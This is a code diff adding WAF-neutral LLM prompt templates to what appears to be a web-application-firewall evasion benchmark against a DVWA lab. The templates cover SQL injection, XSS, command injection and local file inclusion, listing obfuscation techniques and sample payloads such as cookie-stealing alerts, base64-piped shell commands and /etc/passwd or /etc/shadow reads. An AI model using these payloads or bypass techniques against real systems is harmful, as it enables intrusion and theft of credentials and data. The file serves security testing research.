@@ -127,6 +127,45 @@ CATEGORIES = {
             "single-quoted string context: ...WHERE user_id = '<injected "
             "value>'."
         ),
+        # WAF-NEUTRAL version used in --blind mode (fair multi-WAF comparison):
+        # same general MySQL obfuscation techniques, but with NO references to
+        # any specific WAF's rules, rule IDs, or "confirmed dead-end against
+        # this WAF" intelligence -- a generic attacker who does NOT know which
+        # techniques a given WAF blocks. Target-specific facts (the real DVWA
+        # schema, the no-time-based lab-safety rule) are kept, since those are
+        # about the app/backend, not about any WAF.
+        "generic_obfuscation_guide": (
+            "Apply MySQL-compatible obfuscation techniques to the seed payload "
+            "below to produce complex, obfuscated variations. Each variation "
+            "must preserve the EXACT logical/functional effect of the seed. If "
+            "a technique doesn't fit this payload, skip it.\n\n"
+            "- Hexadecimal encoding: represent a character/string as hex via "
+            "UNHEX()/HEX() or a bare 0x literal. Example: 0x61 instead of 'a'.\n"
+            "- String manipulation: build strings via CONCAT(), ASCII(), "
+            "ORD(), CHAR(). Example: CONCAT('a','')='a'.\n"
+            "- Inline comments: break up keywords/syntax with /* ... */. "
+            "Example: 1=1 /*x*/ AND 'a'/*y*/='a'.\n"
+            "- Mathematical logic: replace a literal comparison with an "
+            "equivalent arithmetic expression. Example: (ORD('a')-96)=1.\n"
+            "- Whitespace variations: swap spaces for tabs/newlines (%09, %0a, "
+            "%0b) or restructure spacing without breaking syntax.\n"
+            "- Case randomization: vary keyword casing (SeLeCt, uNiOn).\n"
+            "- Nested subqueries: wrap a literal in a subquery evaluating to "
+            "the same value. Example: (SELECT 'a')='a'.\n"
+            "- NULLIF / conditional functions for indirection. Example: "
+            "NULLIF('a','b')='a'.\n"
+            "- Logical equivalence: swap an exact-match operator for a looser "
+            "one. Example: 'a' LIKE 'a%'.\n"
+            "- Alternative comparison functions: try lesser-used string or "
+            "collation functions in place of a plain '=' wherever a boolean "
+            "condition is needed.\n\n"
+            "HARD RULE: never introduce SLEEP(), BENCHMARK(), or any construct "
+            "that makes the query slow -- shared lab backend, and success is "
+            "judged by response-body text, not timing.\n\n"
+            "Database context (REAL schema, use these exact names): database "
+            "'dvwa', table 'users', columns user_id, first_name, last_name. The "
+            "injection lands inside: ...WHERE user_id = '<injected value>'."
+        ),
     },
     "xss": {
         "method": "GET",
@@ -238,6 +277,30 @@ CATEGORIES = {
             "trigger via a different event (onfocus with autofocus, "
             "onpointerenter, onerror) to diversify without changing intent."
         ),
+        # WAF-NEUTRAL version for --blind mode (see sqli's note above).
+        "generic_obfuscation_guide": (
+            "Apply HTML/JS obfuscation techniques to the seed payload below to "
+            "produce variants that still ACTUALLY EXECUTE in a browser -- not "
+            "just survive as text. Every variant must contain a real, unbroken "
+            "execution primitive (a literal tag opener like <script, <svg, "
+            "<img, <body, <iframe, <details, or a literal on*= event handler, "
+            "or a literal javascript: URI). Encoding the tag NAME itself does "
+            "NOT work (browsers never decode entities there). Only obfuscate "
+            "around a real primitive. Skip techniques that don't fit.\n\n"
+            "- Alternative tag/attribute vectors: <img src=x onerror=...>, "
+            "<svg onload=...>, <body onload=...>, <details open ontoggle=...>, "
+            "<iframe src=javascript:...>.\n"
+            "- Case variation: <ImG SrC=x OnErRoR=...>.\n"
+            "- Whitespace/slash substitution inside the tag: "
+            "<img/src=x/onerror=alert(1)>, tabs between attributes.\n"
+            "- Unquoted attribute values: <img src=x onerror=alert(1)>.\n"
+            "- HTML-entity or numeric-character encoding of the ARGUMENT/text "
+            "content (inside alert() or a non-handler attribute value) -- "
+            "never on the tag/attribute name that must parse as HTML.\n"
+            "- Alternate execution triggers: onfocus with autofocus, "
+            "onpointerenter, etc.; swap alert(1) for other observable effects "
+            "like alert(document.cookie)."
+        ),
     },
     "cmdi": {
         "method": "POST",
@@ -328,6 +391,36 @@ CATEGORIES = {
             "hangs a worker forever on either, which breaks it for every "
             "other request in flight, not just this one). Skip any "
             "technique that doesn't fit."
+        ),
+        # WAF-NEUTRAL version for --blind mode (see sqli's note above). Unlike
+        # the CRS-aware guide, this RE-INCLUDES techniques the CRS guide marks
+        # as dead (command substitution, ${IFS}, quote-splitting) -- a blind
+        # attacker doesn't know a given WAF blocks them, so the LLM should try
+        # them and we measure which WAF actually catches them. Only the
+        # lab-safety bounded-output rule (target-specific) is kept.
+        "generic_obfuscation_guide": (
+            "Apply shell-injection obfuscation techniques to the seed payload "
+            "below, targeting this sink: shell_exec('ping -c 4 ' . $ip) on "
+            "Linux. Preserve the exact command intent, just make the literal "
+            "request text harder to pattern-match. Skip techniques that don't "
+            "fit.\n\n"
+            "- Command separators: ; | & && || or a literal newline to chain a "
+            "command after the ping.\n"
+            "- Command substitution: $(cmd) or `cmd`.\n"
+            "- IFS / whitespace substitution: ${IFS}, $IFS$9, or %09 (tab) in "
+            "place of spaces.\n"
+            "- Brace expansion: {cat,/etc/passwd} runs as `cat /etc/passwd` "
+            "without spaces.\n"
+            "- Quote / glob tricks: c''at, ca\"\"t, /???/??t, wildcard paths, "
+            "variable-splitting (a=c;b=at;$a$b).\n"
+            "- Encoding: base64-encode the command and decode-pipe it "
+            "(echo <base64> | base64 -d | sh).\n"
+            "- Case variation and backticks.\n\n"
+            "HARD RULE: whatever runs must produce bounded output and exit -- "
+            "never unbounded output (cat /dev/urandom, yes, tail -f) or "
+            "backgrounding/opening a listener (nc -l, trailing &). PHP "
+            "shell_exec() blocks until the output pipe closes, so those hang "
+            "the shared backend. Stick to id, whoami, cat /etc/passwd, ls, pwd."
         ),
     },
     "lfi": {
@@ -468,6 +561,34 @@ CATEGORIES = {
             "legacy technique only effective on PHP < 5.3.4 -- flag it as "
             "unreliable/likely non-functional here rather than presenting "
             "it as a real vector."
+        ),
+        # WAF-NEUTRAL version for --blind mode (see sqli's note above). Unlike
+        # the CRS-aware guide, this RE-INCLUDES targets/wrappers the CRS guide
+        # marks as dead (/etc/passwd, php://filter, data://, file://) -- a
+        # blind attacker would try them; we measure which WAF catches them.
+        # The output-format instruction (target-specific) is kept.
+        "generic_obfuscation_guide": (
+            "Apply path/wrapper obfuscation techniques to the seed payload "
+            "below, targeting this sink: include($page) with no sanitization, "
+            "on Linux. Preserve the target-file/read intent, just vary the "
+            "literal text. Skip techniques that don't fit; flag any that "
+            "depend on a non-default PHP setting (e.g. allow_url_include).\n\n"
+            "OUTPUT FORMAT: each payload is ONLY the raw value that goes after "
+            "'?page=' in the URL (e.g. '/etc/passwd' or 'php://filter/convert."
+            "base64-encode/resource=...'). Never output PHP code (no "
+            "'include(', no '$_GET', no '$page') -- 'include($page)' in this "
+            "prompt is context describing WHERE your string is used, not text "
+            "to reproduce.\n\n"
+            "- Path traversal: ../../../etc/passwd, with varying depth.\n"
+            "- Absolute paths: /etc/passwd, /etc/shadow, /proc/self/environ, "
+            "or app-specific files like /var/www/html/README.md.\n"
+            "- Traversal obfuscation: doubled slashes/dots (....// style).\n"
+            "- URL-encoding the traversal (%2e%2e%2f for ../), or "
+            "double-encoding (%252e%252e%252f) to survive a decode layer.\n"
+            "- Stream wrappers: php://filter/convert.base64-encode/resource=..., "
+            "php://input, data://, file://, expect://.\n"
+            "- Null-byte suffix (%00) -- legacy, PHP < 5.3.4 only, flag as "
+            "unreliable."
         ),
     },
 }
